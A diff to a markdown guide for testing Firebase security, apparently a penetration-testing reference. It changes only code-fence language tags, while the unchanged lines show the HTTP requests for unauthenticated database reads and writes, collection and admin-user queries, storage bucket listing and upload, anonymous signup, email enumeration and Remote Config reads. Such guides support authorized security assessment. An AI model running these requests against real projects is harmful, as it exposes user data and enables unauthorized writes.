@@ -34,7 +34,7 @@ Search HTML/JS for Firebase config keys: `firebaseConfig`, `apiKey`,
 
 ## Realtime Database Testing
 
-```
+```http
 GET https://PROJECT-ID.firebaseio.com/.json
 ```
 
@@ -42,7 +42,7 @@ Non-null response = unauthenticated read access.
 
 Collection enumeration:
 
-```
+```http
 GET https://PROJECT-ID.firebaseio.com/users.json
 GET https://PROJECT-ID.firebaseio.com/accounts.json
 GET https://PROJECT-ID.firebaseio.com/orders.json
@@ -53,7 +53,7 @@ GET https://PROJECT-ID.firebaseio.com/config.json
 
 Query capabilities:
 
-```
+```http
 GET https://PROJECT-ID.firebaseio.com/users.json?orderBy="email"&equalTo="admin@target.com"
 GET https://PROJECT-ID.firebaseio.com/users.json?orderBy="role"&equalTo="admin"
 GET https://PROJECT-ID.firebaseio.com/users.json?shallow=true
@@ -62,7 +62,7 @@ GET https://PROJECT-ID.firebaseio.com/users.json?limitToFirst=10
 
 Write test:
 
-```
+```http
 PUT https://PROJECT-ID.firebaseio.com/test-write.json
 Content-Type: application/json
 
@@ -73,7 +73,7 @@ Cleanup: `DELETE https://PROJECT-ID.firebaseio.com/test-write.json`
 
 ## Firestore Testing
 
-```
+```http
 GET https://firestore.googleapis.com/v1/projects/PROJECT-ID/databases/(default)/documents/COLLECTION
 ```
 
@@ -95,7 +95,7 @@ Common regions: `us-central1`, `us-east1`, `europe-west1`, `asia-east1`
 
 ## Storage Bucket Testing
 
-```
+```http
 GET https://firebasestorage.googleapis.com/v0/b/PROJECT-ID.appspot.com/o/
 ```
 
@@ -103,7 +103,7 @@ Download: `GET .../o/PATH%2FTO%2FFILE?alt=media` (encode `/` as `%2F`)
 
 Upload test:
 
-```
+```http
 POST https://firebasestorage.googleapis.com/v0/b/PROJECT-ID.appspot.com/o/test-upload.txt
 Content-Type: text/plain
 
@@ -118,7 +118,7 @@ Sensitive paths: `uploads/`, `images/`, `documents/`, `backups/`,
 
 Anonymous Auth:
 
-```
+```http
 POST https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=API_KEY
 Content-Type: application/json
 
@@ -130,7 +130,7 @@ Returns `idToken` → anonymous auth enabled. Use as `?auth=TOKEN` on DB or
 
 Open Signup:
 
-```
+```http
 POST https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=API_KEY
 Content-Type: application/json
 
@@ -139,7 +139,7 @@ Content-Type: application/json
 
 Email Enumeration:
 
-```
+```http
 POST https://identitytoolkit.googleapis.com/v1/accounts:createAuthUri?key=API_KEY
 Content-Type: application/json
 
@@ -150,7 +150,7 @@ Response includes `"registered": true/false` and `"signinMethods"`.
 
 ## Firebase Remote Config
 
-```
+```http
 GET https://firebaseremoteconfig.googleapis.com/v1/projects/PROJECT-ID/remoteConfig
 ```
 
